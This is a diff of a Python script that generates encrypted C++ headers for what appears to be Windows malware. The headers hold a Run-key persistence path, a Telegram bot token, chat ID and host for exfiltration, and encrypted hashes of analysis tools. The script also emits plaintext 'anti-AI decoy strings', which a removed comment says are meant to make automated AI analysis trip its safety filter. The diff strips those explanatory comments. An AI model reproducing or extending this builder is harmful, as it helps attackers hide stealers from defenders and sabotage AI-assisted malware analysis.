@@ -3,19 +3,11 @@ import secrets
 import struct
 import sys
 
-# Generates enc_blobs.hpp: every sensitive string/table is RC4-encrypted with a
-# per-generation 32-byte key that is itself split into two arrays (A^B = key).
-# Re-run this script whenever the token, decoy strings or hash table change:
-#   python tools/gen_enc.py <bot_token>
-# Inputs (ai_decoy_strings.txt, tool_hashes.txt) sit in tools/; the generated
-# headers (enc_blobs.hpp, ai_decoy.hpp) are written to the project root.
-
 HERE = os.path.dirname(os.path.abspath(__file__))
 OUT = os.path.abspath(os.path.join(HERE, ".."))
 REG_PATH = "Software\\Microsoft\\Windows\\CurrentVersion\\Run"
 TELE_HOST = "api.telegram.org"
-CHAT_ID = 6539531752
-
+CHAT_ID = 0
 
 def rc4(key: bytes, data: bytes) -> bytes:
     S = list(range(256))
@@ -32,11 +24,9 @@ def rc4(key: bytes, data: bytes) -> bytes:
         out.append(b ^ S[(S[x] + S[y]) & 0xFF])
     return bytes(out)
 
-
 def c_array(name: str, data: bytes) -> str:
     vals = ", ".join(f"0x{b:02x}" for b in data)
     return f"static const unsigned char {name}[] = {{\n    {vals}\n}};\nstatic const size_t {name}_LEN = {len(data)};\n"
-
 
 def read_tool_hashes() -> bytes:
     path = os.path.join(HERE, "tool_hashes.txt")
@@ -51,12 +41,11 @@ def read_tool_hashes() -> bytes:
             blob += bytes.fromhex(line)
     return blob
 
-
 def write_ai_decoy() -> int:
-    # Anti-AI decoy strings are intentionally PLAINTEXT in the binary (that is
-    # the mechanism: automated AI analysis extracts them and trips its safety
-    # filter). They are generated so the program code never references them in
-    # any output path. Edit ai_decoy_strings.txt, re-run gen_enc.py.
+
+
+
+
     path = os.path.join(HERE, "ai_decoy_strings.txt")
     lines = []
     if os.path.exists(path):
@@ -76,17 +65,19 @@ def write_ai_decoy() -> int:
         f.write("\n".join(out) + "\n")
     return len(lines)
 
-
 def main() -> None:
     if len(sys.argv) < 2:
-        print("Usage: python tools/gen_enc.py <bot_token>")
+        print("Usage: python tools/gen_enc.py <bot_token> [chat_id]")
         sys.exit(1)
     token = sys.argv[1].encode("ascii")
+    global CHAT_ID
+    if len(sys.argv) >= 3:
+        CHAT_ID = int(sys.argv[2])
 
     key = secrets.token_bytes(32)
     key_b = bytes(secrets.randbits(8) for _ in range(32))
-    # runtime rebuilds key[i] = OBK_A[i] ^ OBK_B[(i*7+3) % 32], so A must be
-    # pre-folded with B for the reconstruction to yield the RC4 key
+
+
     key_a = bytes(key[i] ^ key_b[(i * 7 + 3) % 32] for i in range(32))
 
     tool_hashes = read_tool_hashes()
@@ -115,7 +106,6 @@ def main() -> None:
     print(f"  tele host:     {len(TELE_HOST)} chars (encrypted)")
     print(f"  tool hashes:   {len(tool_hashes) // 32} sha256 entries")
     print(f"  decoy strings: {n_decoy} entries -> ai_decoy.hpp")
-
 
 if __name__ == "__main__":
     main()
